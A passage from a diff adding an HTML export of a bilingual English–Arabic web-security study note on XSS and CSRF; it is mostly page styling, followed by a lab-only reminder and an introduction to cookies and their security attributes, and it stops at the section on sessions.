@@ -1,0 +1,1826 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="light">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="generator" content="single-html-export v0.10.1">
+  <!-- Third-party notices for what is inlined in this file:
+       · Lucide (ISC) https://lucide.dev — icon artwork. (c) Lucide Icons and Contributors;
+         Feather-derived parts (c) Cole Bemis (MIT).
+       · jelly-ui (MIT) https://jelly-ui.com — design tokens and component vocabulary.
+       고지를 저장소 README 에만 두지 않는 이유: 이 파일은 손을 떠나 **혼자 돌아다니는 사본**이고,
+       두 라이선스 다 「사본에 고지를 포함하라」 고 요구한다. 저장소를 못 보는 사본이 기본값이다. -->
+  <title>Web Security — XSS &amp; CSRF: From Zero to Exploit &amp; Defense</title>
+  <style>
+    @font-face {
+      font-family: "Pretendard Local";
+      src: local("Pretendard Variable"), local("PretendardVariable"), local("Pretendard");
+      font-weight: 45 920;
+      font-display: swap;
+    }
+
+    /* Jelly-UI 디자인 시스템 토큰 */
+    :root, [data-theme="light"] {
+      --jelly-bg-page: #f8fafc;
+      --jelly-bg-card: #ffffff;
+      --jelly-bg-subtle: #f1f5f9;
+      --jelly-bg-muted: #e2e8f0;
+      
+      --jelly-text-default: #0f172a;
+      --jelly-text-muted: #64748b;
+      --jelly-text-subtle: #94a3b8;
+      
+      --jelly-border-default: #e2e8f0;
+      --jelly-border-subtle: #cbd5e1;
+      
+      --jelly-accent-default: #3b82f6;
+      --jelly-accent-subtle: #eff6ff;
+      --jelly-accent-border: #bfdbfe;
+      --jelly-accent-text: #1d4ed8;
+      
+      --jelly-code-bg: #f8fafc;
+      --jelly-code-border: #e2e8f0;
+      --jelly-code-text: #0f172a;
+      
+      --jelly-mark-bg: #fef08a;
+      --jelly-mark-text: #854d0e;
+      
+      --jelly-radius-xs: 4px;
+      --jelly-radius-sm: 8px;
+      --jelly-radius-md: 12px;
+      --jelly-radius-lg: 18px;
+      --jelly-radius-pill: 9999px;
+      
+      --jelly-shadow-card: 0 10px 25px -5px rgba(0, 0, 0, 0.05), 0 8px 10px -6px rgba(0, 0, 0, 0.03);
+      --jelly-shadow-sm: 0 1px 3px 0 rgba(0, 0, 0, 0.05);
+      --jelly-shadow-md: 0 4px 6px -1px rgba(0, 0, 0, 0.07);
+    }
+
+    /* 다크 토큰은 화면 전용이다 — 인쇄에서는 :root 의 라이트 값이 그대로 이겨서,
+       다크로 보던 문서를 인쇄해도 흰 종이에 흰 글씨가 나오지 않는다. 값을 복사해
+       @media print 에 다시 적지 않는 이유이기도 하다(사본은 갈라진다). */
+    @media screen {
+    [data-theme="dark"] {
+      --jelly-bg-page: #0b0f19;
+      --jelly-bg-card: #151d2f;
+      --jelly-bg-subtle: #1e293b;
+      --jelly-bg-muted: #334155;
+      
+      --jelly-text-default: #f8fafc;
+      --jelly-text-muted: #94a3b8;
+      --jelly-text-subtle: #64748b;
+      
+      --jelly-border-default: #243048;
+      --jelly-border-subtle: #334155;
+      
+      --jelly-accent-default: #60a5fa;
+      --jelly-accent-subtle: #172554;
+      --jelly-accent-border: #1e3a8a;
+      --jelly-accent-text: #93c5fd;
+      
+      --jelly-code-bg: #0f172a;
+      --jelly-code-border: #243048;
+      --jelly-code-text: #f1f5f9;
+      
+      --jelly-mark-bg: #854d0e;
+      --jelly-mark-text: #fef08a;
+      
+      --jelly-shadow-card: 0 10px 25px -5px rgba(0, 0, 0, 0.4), 0 8px 10px -6px rgba(0, 0, 0, 0.3);
+      --jelly-shadow-sm: 0 1px 3px 0 rgba(0, 0, 0, 0.3);
+      --jelly-shadow-md: 0 4px 6px -1px rgba(0, 0, 0, 0.3);
+    }
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      background-color: var(--jelly-bg-page);
+      color: var(--jelly-text-default);
+      font-family: "Pretendard Local", -apple-system, BlinkMacSystemFont, "Apple SD Gothic Neo", "Segoe UI", "Malgun Gothic", Roboto, "Noto Sans KR", sans-serif;
+      font-size: 14px;
+      line-height: 1.72;
+      padding: 40px 20px;
+      display: flex;
+      justify-content: center;
+      transition: background-color 0.25s ease, color 0.25s ease;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    /* 메인 Jelly 카드 컨테이너 */
+    .jelly-container {
+      max-width: 860px;
+      width: 100%;
+      background: var(--jelly-bg-card);
+      border: 1px solid var(--jelly-border-default);
+      border-radius: var(--jelly-radius-lg);
+      box-shadow: var(--jelly-shadow-card);
+      padding: 44px 40px;
+      transition: background-color 0.25s ease, border-color 0.25s ease;
+    }
+
+    @media (max-width: 640px) {
+      body { padding: 14px 8px; }
+      .jelly-container { padding: 20px 16px; border-radius: var(--jelly-radius-md); }
+    }
+
+    /* 문서 헤더 & 메타 */
+    header.doc-header {
+      margin-bottom: 2rem;
+      padding-bottom: 1.2rem;
+      border-bottom: 1px solid var(--jelly-border-default);
+    }
+
+    .doc-header-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: 16px;
+      margin-bottom: 0.5rem;
+    }
+
+    h1.doc-title {
+      font-size: 1.8rem;
+      font-weight: 800;
+      line-height: 1.3;
+      color: var(--jelly-text-default);
+      letter-spacing: -0.025em;
+      word-break: break-word;
+    }
+
+    .doc-meta {
+      font-size: 0.8rem;
+      color: var(--jelly-text-muted);
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 10px;
+    }
+
+    /* 생성기 판 표기 — 읽는 데 방해되지 않게 흐리게 두되, 눈으로도 찾을 수 있어야 한다.
+       기계는 <meta name="generator"> 를 보고 사람은 이 줄을 본다. */
+    .doc-meta .doc-generator {
+      font-size: 0.72rem;
+      color: var(--jelly-text-subtle);
+      font-variant-numeric: tabular-nums;
+    }
+
+    .doc-chips-bar {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 5px;
+      margin-top: 0.8rem;
+    }
+
+    /* Jelly 태그/메타 칩 */
+    .jelly-chip {
+      display: inline-flex;
+      align-items: center;
+      padding: 2px 8px;
+      border-radius: var(--jelly-radius-pill);
+      font-size: 0.74rem;
+      font-weight: 600;
+      letter-spacing: -0.01em;
+      border: 1px solid var(--jelly-border-default);
+      background: var(--jelly-bg-subtle);
+      color: var(--jelly-text-muted);
+    }
+
+    .jelly-chip-type { background: var(--jelly-accent-subtle); color: var(--jelly-accent-text); border-color: var(--jelly-accent-border); }
+    .jelly-chip-status { background: rgba(16, 185, 129, 0.1); color: #059669; border-color: rgba(16, 185, 129, 0.25); }
+    .jelly-chip-confidence { background: rgba(245, 158, 11, 0.1); color: #d97706; border-color: rgba(245, 158, 11, 0.25); }
+    .jelly-chip-topic, .jelly-chip-tag { background: var(--jelly-bg-subtle); color: var(--jelly-text-muted); }
+
+    /* Jelly 테마 전환 아이콘 버튼 */
+    /* 아래 둘(테마 토글·코드 복사)은 JS 가 있어야만 뜻이 있는 컨트롤이라 기본이 숨김이고,
+       스크립트가 실제로 실행됐을 때만 html.js 로 드러난다.
+       (이 주석 안에서는 백틱을 쓰지 않는다 — 이 CSS 전체가 템플릿 문자열이라 거기서 끊긴다.)
+
+       iOS 파일 앱의 미리보기 같은 내장 웹뷰는 JavaScript 를 아예 돌리지 않는다. 거기서는
+       이 버튼들이 «눌러도 아무 일 없는 장식»이 되는데, 없는 것보다 나쁘다 — 사용자는 기능이
+       고장 났다고 읽는다. 플랫폼을 목록으로 짐작하지 않고(오늘 그 방식으로 세 번 틀렸다)
+       «JS 가 도는가»라는 실제 조건을 본다. 이미지·다이어그램·구문 강조는 정적이라 그대로 나온다. */
+    .jelly-theme-toggle {
+      background: var(--jelly-bg-subtle);
+      color: var(--jelly-text-default);
+      border: 1px solid var(--jelly-border-default);
+      width: 34px;
+      height: 34px;
+      border-radius: var(--jelly-radius-md);
+      font-size: 1rem;
+      cursor: pointer;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      transition: all 0.2s ease;
+      user-select: none;
+      padding: 0;
+      flex-shrink: 0;
+    }
+
+    .jelly-theme-toggle:hover {
+      background: var(--jelly-bg-muted);
+      transform: scale(1.06);
+    }
+
+    /* 본문 마크다운 타이포그래피 */
+    .markdown-body h1, .markdown-body h2, .markdown-body h3, 
+    .markdown-body h4, .markdown-body h5, .markdown-body h6 {
+      margin-top: 1.8rem;
+      margin-bottom: 0.75rem;
+      font-weight: 700;
+      line-height: 1.35;
+      color: var(--jelly-text-default);
+      letter-spacing: -0.02em;
+      word-break: break-word;
+    }
+
+    .markdown-body h1 { font-size: 1.48rem; border-bottom: 1px solid var(--jelly-border-default); padding-bottom: 0.3rem; }
+    .markdown-body h2 { font-size: 1.25rem; border-bottom: 1px solid var(--jelly-border-default); padding-bottom: 0.3rem; }
+    .markdown-body h3 { font-size: 1.08rem; }
+    .markdown-body h4 { font-size: 0.98rem; }
+    .markdown-body h5 { font-size: 0.88rem; }
+    .markdown-body h6 { font-size: 0.80rem; color: var(--jelly-text-muted); }
+
+    .markdown-body p {
+      margin-bottom: 1.05rem;
+    }
+
+    /* 링크 스타일 */
+    .markdown-body a {
+      color: var(--jelly-accent-default);
+      text-decoration: none;
+      font-weight: 500;
+      transition: color 0.15s ease;
+    }
+
+    .markdown-body a:hover {
+      text-decoration: underline;
+    }
+
+    /* 옵시디언 위키링크 ([[노트명]]) -> Jelly 알약 칩 스타일 */
+    .markdown-body a.obsidian-internal-link,
+    .markdown-body a.internal-link {
+      display: inline-flex;
+      align-items: center;
+      background: var(--jelly-accent-subtle);
+      color: var(--jelly-accent-text);
+      padding: 1px 8px;
+      margin: 0 2px;
+      border-radius: var(--jelly-radius-sm);
+      font-size: 0.9em;
+      font-weight: 600;
+      text-decoration: none;
+      border: 1px solid var(--jelly-accent-border);
+      vertical-align: baseline;
+      transition: all 0.15s ease;
+    }
+
+    .markdown-body a.obsidian-internal-link:hover,
+    .markdown-body a.internal-link:hover {
+      background: var(--jelly-accent-default);
+      color: #ffffff;
+      border-color: var(--jelly-accent-default);
+      text-decoration: none;
+      transform: translateY(-1px);
+      box-shadow: var(--jelly-shadow-sm);
+    }
+
+    /* 형광펜 (Highlight: ==text==) */
+    .markdown-body mark {
+      background-color: var(--jelly-mark-bg);
+      color: var(--jelly-mark-text);
+      padding: 2px 5px;
+      border-radius: var(--jelly-radius-xs);
+      font-weight: 500;
+    }
+
+    /* 목록 */
+    .markdown-body ul, .markdown-body ol {
+      margin-bottom: 1.15rem;
+      padding-left: 1.6rem;
+    }
+
+    .markdown-body li {
+      margin-bottom: 0.35rem;
+    }
+
+    .markdown-body li > ul, .markdown-body li > ol {
+      margin-top: 0.35rem;
+      margin-bottom: 0.35rem;
+      padding-left: 1.6rem;
+    }
+
+    /* 체크박스 / 태스크 목록 */
+    .markdown-body ul.contains-task-list {
+      padding-left: 0.2rem;
+      list-style: none;
+    }
+
+    .markdown-body ul.contains-task-list ul.contains-task-list,
+    .markdown-body ul.contains-task-list ul,
+    .markdown-body li.task-list-item ul {
+      padding-left: 1.75rem;
+      margin-top: 0.4rem;
+      margin-bottom: 0.4rem;
+    }
+
+    .markdown-body .task-list-item,
+    .markdown-body li:has(input[type="checkbox"]) {
+      list-style-type: none;
+      margin-left: 0;
+      margin-bottom: 0.4rem;
+      line-height: 1.6;
+    }
+
+    .markdown-body input[type="checkbox"] {
+      appearance: none;
+      -webkit-appearance: none;
+      width: 14px;
+      height: 14px;
+      min-width: 14px;
+      min-height: 14px;
+      border: 1.5px solid var(--jelly-border-subtle);
+      border-radius: 4px;
+      background: var(--jelly-bg-card);
+      cursor: pointer;
+      display: inline-grid;
+      place-content: center;
+      vertical-align: middle;
+      margin: 0 6px 0 0 !important;
+      position: relative;
+      top: -1px;
+      transition: all 0.15s ease;
+    }
+
+    .markdown-body input[type="checkbox"]:checked {
+      background: var(--jelly-accent-default);
+      border-color: var(--jelly-accent-default);
+    }
+
+    .markdown-body input[type="checkbox"]:checked::before {
+      content: "";
+      width: 7px;
+      height: 3.5px;
+      border-left: 1.8px solid #fff;
+      border-bottom: 1.8px solid #fff;
+      transform: rotate(-45deg) translate(0.5px, -0.5px);
+    }
+
+    /* Jelly 인용구 */
+    .markdown-body blockquote {
+      margin: 1.3rem 0;
+      padding: 0.85rem 1.3rem;
+      border-left: 4px solid var(--jelly-accent-default);
+      background-color: var(--jelly-bg-subtle);
+      border-radius: 0 var(--jelly-radius-sm) var(--jelly-radius-sm) 0;
+      color: var(--jelly-text-muted);
+      font-style: normal;
+    }
+
+    .markdown-body blockquote p {
+      margin-bottom: 0.55rem;
+    }
+
+    .markdown-body blockquote > :last-child {
+      margin-bottom: 0 !important;
+    }
+
+    .markdown-body blockquote > :first-child {
+      margin-top: 0 !important;
+    }
+
+    .markdown-body blockquote blockquote {
+      margin: 0.75rem 0;
+      padding: 0.6rem 1rem;
+    }
+
+    /* Jelly 코드 & 코드 블록 */
+    .markdown-body code {
+      font-family: ui-monospace, SFMono-Regular, "SF Mono", "JetBrains Mono", Menlo, Consolas, "Liberation Mono", monospace;
+      font-size: 0.88em;
+      background-color: var(--jelly-code-bg);
+      color: var(--jelly-code-text);
+      padding: 0.2em 0.45em;
+      border-radius: var(--jelly-radius-sm);
+      border: 1px solid var(--jelly-code-border);
+    }
+
+    /* 넘칠 수 있는 것 셋 — **페이지가 아니라 자기 상자가 감당한다.**
+       내보낸 문서는 어느 폭에서 열릴지 알 수 없는데, 넘치는 것을 페이지가 감당하면 본문 전체가
+       가로로 밀려 글줄까지 잘린다. 셋을 한자리에 묶어 두는 것은 **하나가 빠지면 그 하나에서
+       페이지가 밀리기 때문**이다(실제로 표만 빠져 있었다). 인쇄에서 푸는 예외도 같은 셋이다. */
+    .markdown-body pre,
+    .markdown-body .jelly-table-scroll,
+    .markdown-body .mermaid,
+    .markdown-body .mermaid-rendered {
+      overflow-x: auto;
+      -webkit-overflow-scrolling: touch;
+    }
+
+    .markdown-body pre {
+      position: relative;
+      background-color: var(--jelly-code-bg);
+      padding: 1.2rem 1.3rem;
+      border-radius: var(--jelly-radius-md);
+      margin: 1.4rem 0;
+      border: 1px solid var(--jelly-code-border);
+      box-shadow: var(--jelly-shadow-sm);
+    }
+
+    .markdown-body pre code {
+      background: none;
+      padding: 0;
+      border: none;
+      font-size: 0.9rem;
+      line-height: 1.6;
+    }
+
+    /* 코드 블록 복사 버튼 */
+    html.js .jelly-theme-toggle { display: inline-flex; }
+    html.js .markdown-body .copy-code-button { display: inline-flex; }
+
+    .markdown-body .copy-code-button {
+      display: none;
+      position: absolute;
+      top: 9px;
+      right: 9px;
+      background: var(--jelly-bg-card);
+      color: var(--jelly-text-muted);
+      border: 1px solid var(--jelly-border-default);
+      border-radius: var(--jelly-radius-sm);
+      padding: 3px 8px;
+      font-size: 0.76rem;
+      font-weight: 600;
+      cursor: pointer;
+      align-items: center;
+      gap: 4px;
+      opacity: 0.6;
+      transition: all 0.15s ease;
+      z-index: 10;
+    }
+
+    .markdown-body pre:hover .copy-code-button {
+      opacity: 1;
+    }
+
+    .markdown-body .copy-code-button:hover {
+      background: var(--jelly-accent-default);
+      color: #fff;
+      border-color: var(--jelly-accent-default);
+      transform: translateY(-1px);
+    }
+
+    /* 구문 강조 (Syntax Highlighting Tokens) */
+    .token.comment, .token.prolog, .token.doctype, .token.cdata { color: #64748b; font-style: italic; }
+    .token.punctuation { color: #94a3b8; }
+    .token.property, .token.tag, .token.boolean, .token.number, .token.constant, .token.symbol { color: #d97706; }
+    .token.selector, .token.attr-name, .token.string, .token.char, .token.builtin, .token.inserted { color: #059669; }
+    .token.operator, .token.entity, .token.url { color: #0284c7; }
+    .token.atrule, .token.attr-value, .token.keyword { color: #7c3aed; font-weight: 600; }
+    .token.function, .token.class-name { color: #2563eb; }
+    .token.regex, .token.important, .token.variable { color: #ea580c; }
+
+    @media screen {
+    [data-theme="dark"] .token.comment, [data-theme="dark"] .token.prolog, [data-theme="dark"] .token.doctype, [data-theme="dark"] .token.cdata { color: #64748b; }
+    [data-theme="dark"] .token.punctuation { color: #64748b; }
+    [data-theme="dark"] .token.property, [data-theme="dark"] .token.tag, [data-theme="dark"] .token.boolean, [data-theme="dark"] .token.number, [data-theme="dark"] .token.constant, [data-theme="dark"] .token.symbol { color: #fbbf24; }
+    [data-theme="dark"] .token.selector, [data-theme="dark"] .token.attr-name, [data-theme="dark"] .token.string, [data-theme="dark"] .token.char, [data-theme="dark"] .token.builtin, [data-theme="dark"] .token.inserted { color: #34d399; }
+    [data-theme="dark"] .token.operator, [data-theme="dark"] .token.entity, [data-theme="dark"] .token.url { color: #38bdf8; }
+    [data-theme="dark"] .token.atrule, [data-theme="dark"] .token.attr-value, [data-theme="dark"] .token.keyword { color: #c084fc; }
+    [data-theme="dark"] .token.function, [data-theme="dark"] .token.class-name { color: #60a5fa; }
+    [data-theme="dark"] .token.regex, [data-theme="dark"] .token.important, [data-theme="dark"] .token.variable { color: #fb923c; }
+    }
+
+    /* Jelly 테이블 — **상자와 표를 나눈다.**
+       열이 많은 표는 내용이 요구하는 만큼 넓어지는데, 그것을 페이지가 감당하면 본문 전체가
+       가로로 밀려 글줄까지 잘려 나간다. 그래서 스크롤은 표를 감싼 상자가 맡고 테두리·모서리·
+       그림자도 그 상자가 갖는다 — 표에 걸면 스크롤할 때 테두리가 같이 흘러가 상자가 깨진다.
+       mermaid 도 같은 구조다(.mermaid-rendered). */
+    .markdown-body .jelly-table-scroll {
+      margin: 1.5rem 0;
+      border-radius: var(--jelly-radius-md);
+      border: 1px solid var(--jelly-border-default);
+      background: var(--jelly-bg-card);
+      box-shadow: var(--jelly-shadow-sm);
+    }
+
+    .markdown-body table {
+      /* 좁은 표는 지금까지처럼 폭을 채우고, 넓은 표는 필요한 만큼 넘어간다(상자가 스크롤한다). */
+      min-width: 100%;
+      border-collapse: separate;
+      border-spacing: 0;
+      margin: 0;
+      font-size: 0.88rem;
+      background: var(--jelly-bg-card);
+    }
+
+    .markdown-body th {
+      background-color: var(--jelly-bg-subtle);
+      color: var(--jelly-text-default);
+      font-weight: 700;
+      padding: 9px 12px;
+      border-bottom: 1px solid var(--jelly-border-default);
+      border-right: 1px solid var(--jelly-border-default);
+      text-align: center !important;
+      vertical-align: middle;
+      letter-spacing: -0.01em;
+    }
+
+    .markdown-body th:last-child {
+      border-right: none;
+    }
+
+    .markdown-body td {
+      padding: 8px 12px;
+      border-bottom: 1px solid var(--jelly-border-default);
+      border-right: 1px solid var(--jelly-border-default);
+      color: var(--jelly-text-default);
+      vertical-align: middle;
+    }
+
+    .markdown-body td:last-child {
+      border-right: none;
+    }
+
+    .markdown-body tr:last-child td {
+      border-bottom: none;
+    }
+
+    .markdown-body tr:nth-child(even) td {
+      background-color: rgba(125, 125, 125, 0.025);
+    }
+
+    .markdown-body tr:hover td {
+      background-color: var(--jelly-bg-subtle);
+    }
+
+    /* 이미지 */
+    .markdown-body img {
+      max-width: 100%;
+      height: auto;
+      border-radius: var(--jelly-radius-md);
+      margin: 1.3rem auto;
+      display: block;
+      border: 1px solid var(--jelly-border-default);
+      box-shadow: var(--jelly-shadow-sm);
+    }
+
+    /* 옵시디언 Callout (Jelly Card 스펙) */
+    .markdown-body .callout {
+      margin: 1.3rem 0;
+      padding: 1rem 1.25rem;
+      border-left: 4px solid var(--jelly-accent-default);
+      background-color: var(--jelly-bg-subtle);
+      border-radius: var(--jelly-radius-md);
+      border-top: 1px solid var(--jelly-border-default);
+      border-right: 1px solid var(--jelly-border-default);
+      border-bottom: 1px solid var(--jelly-border-default);
+      box-shadow: var(--jelly-shadow-sm);
+    }
+
+    .markdown-body .callout-title {
+      font-weight: 700;
+      display: flex;
+      /* center 로 두면 제목이 여러 줄로 접힐 때(좁은 폰 화면) 아이콘이 제목 «블록» 기준으로
+         가운데에 내려앉는다. 아이콘이 붙어야 하는 곳은 첫 줄이므로 위로 정렬한다. */
+      align-items: flex-start;
+      gap: 6px;
+      margin-bottom: 0.45rem;
+      color: var(--jelly-text-default);
+      font-size: 0.94rem;
+      line-height: 1.4;
+    }
+
+    .markdown-body .callout-icon {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+      width: 0.95em;
+      /* 상자 높이를 첫 줄 상자와 같게(= .callout-title 의 line-height) 잡고 그 안에서 가운데
+         정렬한다. margin-top 에 보정값을 박는 것보다 낫다 — line-height 를 고쳐도 따라온다. */
+      height: 1.4em;
+      max-width: 14px;
+      color: inherit;
+    }
+
+    .markdown-body .callout-icon svg,
+    .markdown-body .svg-icon {
+      width: 0.95em;
+      height: 0.95em;
+      max-width: 14px;
+      max-height: 14px;
+      display: block;
+      stroke-width: 2;
+    }
+
+    .markdown-body .callout-title-inner {
+      font-weight: 700;
+      display: inline;
+    }
+
+    .markdown-body .callout-content {
+      font-size: 0.90rem;
+      color: var(--jelly-text-default);
+    }
+
+    .markdown-body .callout-content > :last-child {
+      margin-bottom: 0;
+    }
+
+    /* Callout 유형별 Jelly 테마 */
+    .markdown-body .callout[data-callout="info"], .markdown-body .callout[data-callout="todo"] {
+      border-left-color: #3b82f6;
+      background-color: rgba(59, 130, 246, 0.05);
+      border-color: rgba(59, 130, 246, 0.2);
+    }
+    .markdown-body .callout[data-callout="warning"], .markdown-body .callout[data-callout="warn"], .markdown-body .callout[data-callout="caution"] {
+      border-left-color: #f59e0b;
+      background-color: rgba(245, 158, 11, 0.06);
+      border-color: rgba(245, 158, 11, 0.2);
+    }
+    .markdown-body .callout[data-callout="danger"], .markdown-body .callout[data-callout="error"], .markdown-body .callout[data-callout="failure"] {
+      border-left-color: #ef4444;
+      background-color: rgba(239, 68, 68, 0.06);
+      border-color: rgba(239, 68, 68, 0.2);
+    }
+    .markdown-body .callout[data-callout="success"], .markdown-body .callout[data-callout="check"], .markdown-body .callout[data-callout="done"] {
+      border-left-color: #10b981;
+      background-color: rgba(16, 185, 129, 0.06);
+      border-color: rgba(16, 185, 129, 0.2);
+    }
+    .markdown-body .callout[data-callout="tip"], .markdown-body .callout[data-callout="hint"], .markdown-body .callout[data-callout="important"] {
+      border-left-color: #06b6d4;
+      background-color: rgba(6, 182, 212, 0.06);
+      border-color: rgba(6, 182, 212, 0.2);
+    }
+    .markdown-body .callout[data-callout="quote"], .markdown-body .callout[data-callout="cite"] {
+      border-left-color: #8b5cf6;
+      background-color: rgba(139, 92, 246, 0.06);
+      border-color: rgba(139, 92, 246, 0.2);
+    }
+    .markdown-body .callout[data-callout="question"], .markdown-body .callout[data-callout="help"], .markdown-body .callout[data-callout="faq"] {
+      border-left-color: #ec4899;
+      background-color: rgba(236, 72, 153, 0.06);
+      border-color: rgba(236, 72, 153, 0.2);
+    }
+    .markdown-body .callout[data-callout="bug"] {
+      border-left-color: #f43f5e;
+      background-color: rgba(244, 63, 94, 0.06);
+      border-color: rgba(244, 63, 94, 0.2);
+    }
+    .markdown-body .callout[data-callout="example"] {
+      border-left-color: #6366f1;
+      background-color: rgba(99, 102, 241, 0.06);
+      border-color: rgba(99, 102, 241, 0.2);
+    }
+
+    /* 머메이드(Mermaid) 다이어그램 카드 */
+    .markdown-body .mermaid,
+    .markdown-body .block-language-mermaid,
+    .markdown-body .mermaid-rendered {
+      display: flex;
+      /* safe: 그림이 상자보다 넓으면 가운데 정렬을 버리고 왼쪽부터 놓는다.
+         그냥 center 면 넘친 왼쪽이 스크롤로도 닿지 않는 자리로 잘려 나간다. */
+      justify-content: safe center;
+      margin: 1.6rem 0;
+      background-color: var(--jelly-bg-subtle);
+      padding: 1.6rem;
+      border-radius: var(--jelly-radius-md);
+      border: 1px solid var(--jelly-border-default);
+      box-shadow: var(--jelly-shadow-sm);
+    }
+
+    .markdown-body .mermaid svg,
+    .markdown-body .block-language-mermaid svg,
+    .markdown-body .mermaid-rendered svg {
+      /* 줄이지 않는다. 넓은 그림을 상자 폭에 맞춰 줄이면 글씨가 읽히지 않으므로
+         svg 의 width 속성(원래 크기)대로 두고, 넘치면 위 스크롤 상자가 맡는다. */
+      max-width: none;
+      flex-shrink: 0;
+      height: auto;
+      display: block;
+    }
+
+    /* 구분선 */
+    .markdown-body hr {
+      border: none;
+      height: 1px;
+      background-color: var(--jelly-border-default);
+      margin: 2.2rem 0;
+    }
+
+    /* 키캡 (<kbd>) */
+    .markdown-body kbd {
+      background: var(--jelly-bg-subtle);
+      border: 1px solid var(--jelly-border-subtle);
+      border-bottom-width: 2px;
+      border-radius: var(--jelly-radius-xs);
+      padding: 2px 6px;
+      font-size: 0.82em;
+      font-family: inherit;
+    }
+
+    /* 인쇄 최적화 */
+    @media print {
+      body { background: #fff !important; padding: 0; }
+      .jelly-container { box-shadow: none; border: none; padding: 0; max-width: 100%; }
+      .jelly-theme-toggle, .copy-code-button { display: none !important; }
+      /* 종이는 스크롤이 없다 — 스크롤 상자를 그대로 두면 넘치는 열이 **잘린 채 인쇄된다.**
+         넘치게 두면 적어도 프린터의 축소·분할이 그것을 볼 수 있다. */
+      .markdown-body .jelly-table-scroll,
+      .markdown-body .mermaid,
+      .markdown-body .mermaid-rendered,
+      .markdown-body pre { overflow: visible !important; }
+    }
+  </style>
+</head>
+<body>
+  <div class="jelly-container">
+    <header class="doc-header">
+      <div class="doc-header-top">
+        <h1 class="doc-title">Web Security — XSS &amp; CSRF: From Zero to Exploit &amp; Defense</h1>
+        <button class="jelly-theme-toggle" id="theme-toggle" type="button" aria-label="Toggle theme" title="Switch to dark mode"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 3a6 6 0 0 0 9 9 9 9 0 1 1-9-9Z"/></svg></button>
+      </div>
+      <div class="doc-meta">
+        <span>Exported: 12/10/2026, 7:35:51 PM</span>
+        <span class="doc-generator">single-html-export v0.10.1</span>
+      </div>
+      
+    </header>
+    <main class="markdown-body">
+      
+<blockquote dir="auto">
+<p><strong>Lab-only reminder:</strong> All payloads here are for <strong>authorized labs</strong> (DVWA, PortSwigger Web Security Academy, OWASP Juice Shop, bWAPP). Never test on systems you don't own or have written permission for.<br>
+<strong>تنبيه:</strong> كل الـ payloads دي للتجربة في <strong>Labs مصرح بيها</strong> بس. ممنوع تجربها على أي سيستم مش بتاعك أو معاكش إذن مكتوب عليه.</p>
+</blockquote>
+<hr>
+<h1 data-heading="Part A — Cross-Site Scripting (XSS)" dir="auto">Part A — Cross-Site Scripting (XSS)</h1>
+<h2 data-heading="A1- What are Cookies?" dir="auto">A1- What are Cookies?</h2>
+<p dir="auto">A <strong>cookie</strong> is a small piece of data (name=value) that the <strong>server asks the browser to store</strong>. The browser then sends it back <strong>automatically</strong> with every later request to that same site. HTTP is <em>stateless</em> (the server forgets you after each request), so cookies are how websites "remember" things like login state, language, or shopping cart.</p>
+<p dir="auto">الـ <strong>Cookie</strong> عبارة عن ملف نصي صغير (name=value) السيرفر بيطلب من المتصفح يخزنه. بعد كده المتصفح بيبعته <strong>أوتوماتيك</strong> مع كل request للموقع ده. بروتوكول HTTP نفسه <strong>مبيفتكرش</strong> حاجة (Stateless)، فالـ Cookies هي الطريقة اللي الموقع بيفتكرك بيها: أنت عامل Login؟ لغتك إيه؟ إيه اللي في السلة؟</p>
+<pre class="language-http"><code class="language-http is-loaded"><span class="token response-status"><span class="token http-version property">HTTP/1.1</span> <span class="token status-code number">200</span> <span class="token reason-phrase string">OK</span></span>
+<span class="token header"><span class="token header-name keyword">Set-Cookie</span><span class="token punctuation">:</span> <span class="token header-value">session_id=abc123; Path=/; HttpOnly; Secure; SameSite=Lax</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<h3 data-heading="Cookie Attributes" dir="auto">Cookie Attributes</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Attribute</th>
+<th>Meaning</th>
+<th>الشرح بالعربي</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong><code>HttpOnly</code></strong></td>
+<td>JavaScript <strong>cannot</strong> read the cookie via <code>document.cookie</code>.</td>
+<td>الـ JavaScript مش هيعرف يقرا الكوكي. <strong>ده أهم دفاع ضد سرقة الكوكي بـ XSS.</strong></td>
+</tr>
+<tr>
+<td><strong><code>Secure</code></strong></td>
+<td>Cookie is sent only over <strong>HTTPS</strong>.</td>
+<td>الكوكي بتتبعت بس على HTTPS.</td>
+</tr>
+<tr>
+<td><strong><code>SameSite</code></strong></td>
+<td>Controls whether the cookie is sent on <strong>cross-site</strong> requests (<code>Strict</code> / <code>Lax</code> / <code>None</code>).</td>
+<td>بتحدد هل الكوكي تتبعت في الـ requests اللي جاية من موقع تاني ولا لأ. <strong>ده الأساس في الدفاع ضد CSRF.</strong></td>
+</tr>
+<tr>
+<td><strong><code>Domain</code> / <code>Path</code></strong></td>
+<td>Which host and path the cookie belongs to.</td>
+<td>الكوكي بتاعة أنهي دومين وأنهي مسار.</td>
+</tr>
+<tr>
+<td><strong><code>Expires</code> / <code>Max-Age</code></strong></td>
+<td>When the cookie dies. Without it = <em>session cookie</em> (dies when browser closes).</td>
+<td>إمتى الكوكي تموت. من غيرها بتتمسح لما تقفل المتصفح.</td>
+</tr>
+</tbody>
+</table></div>
+<h2 data-heading="A2- What is a Session?" dir="auto">A2- What is a Session?</h2>
